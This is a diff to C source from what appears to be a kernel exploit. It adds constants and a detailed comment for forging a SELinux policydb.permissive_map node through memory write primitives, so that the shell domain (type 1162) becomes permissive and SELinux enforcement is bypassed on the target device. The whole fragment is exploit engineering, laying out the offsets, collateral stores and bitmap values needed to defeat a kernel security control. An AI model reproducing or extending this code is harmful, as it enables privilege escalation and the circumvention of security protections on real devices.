@@ -72,6 +72,29 @@
  * device; QEMU keeps the erecovery carrier. */
 #define GL_PAIR_COUNT 11
 
+/* ---- A2: forged policydb.permissive_map node (GL_CHAIN_ROUTE_A_PERMISSIVE) --
+ * The node lives at S + GL_PERM_NODE_OFF (64B: next@0, maps[6]@8..55,
+ * startbit@56); the second write's value points at S + GL_PERM_VALUE_OFF, whose
+ * +8/+16 the rb_erase collateral store touches.  Both must stay inside free
+ * template space: outside the pair area (0x160 .. 0x160+GL_PAIR_COUNT*0x80) and
+ * outside the PRV / bootid-restore area (S+0x700 .. S+0x720) -- enforced by the
+ * static asserts in r6_compact_tpl_init().
+ * GL_PERM_STARTBIT/GL_PERM_MAPS1 pick the permissive window: maps[1] covers
+ * types startbit+64 .. startbit+127.  maps[0] is NOT usable -- W1's collateral
+ * store overwrites it with &policydb.permissive_map.node. */
+#ifndef GL_PERM_NODE_OFF
+#define GL_PERM_NODE_OFF 0x800u
+#endif
+#ifndef GL_PERM_VALUE_OFF
+#define GL_PERM_VALUE_OFF 0x880u
+#endif
+#ifndef GL_PERM_STARTBIT
+#define GL_PERM_STARTBIT 1098u	/* shell(1162) -> maps[1] bit 0 */
+#endif
+#ifndef GL_PERM_MAPS1
+#define GL_PERM_MAPS1 0xFFFFFFFFFFFFFFFFull
+#endif
+
 struct gl_page {
 	uint64_t base; /* S + GL_HDR: address of payload[0] */
 	uint64_t lock;
